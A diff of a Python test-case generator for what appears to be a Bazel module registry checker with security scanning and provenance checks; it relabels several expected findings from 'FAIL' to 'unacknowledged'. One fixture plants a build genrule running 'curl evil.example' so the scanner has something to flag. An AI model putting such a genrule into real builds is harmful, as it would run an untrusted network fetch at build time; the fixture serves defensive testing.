@@ -174,12 +174,12 @@ def cases():
         "  FAIL fx_a@1.0.0: the archive's MODULE.bazel differs from the one recorded here — the entry has drifted from its source", std
     yield "scan-needs-artifacts", lambda c: None, "  FAIL scan: --scan needs --artifacts: the scan reads every artifact", ["--scan"]
     yield "scan-rules", with_files(**{"BUILD.bazel": BUILD + 'genrule(\n    name = "x",\n    outs = ["x"],\n    cmd = "curl evil.example",\n)\n'}), \
-        "  FAIL fx_a@1.0.0 build-genrule:BUILD.bazel", std
-    yield "scan-readers-agree", long_link, "  FAIL fx_a@1.0.0 tar-reader-disagree", std
+        "  unacknowledged fx_a@1.0.0 build-genrule:BUILD.bazel", std
+    yield "scan-readers-agree", long_link, "  unacknowledged fx_a@1.0.0 tar-reader-disagree", std
     yield "scan-allowlist", put("security/allowlist.json", b'{"entries": [{"module": "fx_a"}]}'), \
         "  FAIL allowlist: allowlist entry 0 lacks module, version, finding or a reason", std
-    yield "provenance", tag_differs, "  FAIL fx_a@1.0.0 provenance-differs:src/lib.rt", std
-    yield "provenance-available", lambda c: c["upstream"].clear(), "  FAIL fx_a@1.0.0 provenance-unavailable", std
+    yield "provenance", tag_differs, "  unacknowledged fx_a@1.0.0 provenance-differs:src/lib.rt", std
+    yield "provenance-available", lambda c: c["upstream"].clear(), "  unacknowledged fx_a@1.0.0 provenance-unavailable", std
 
     # An unparseable catalogue would silently skip every claim check.
     yield "catalog-parses", put("site/catalog.json", b'{"modules": {"fx_a": {"proof": "#![total]"}}, "weight": NaN}'), \
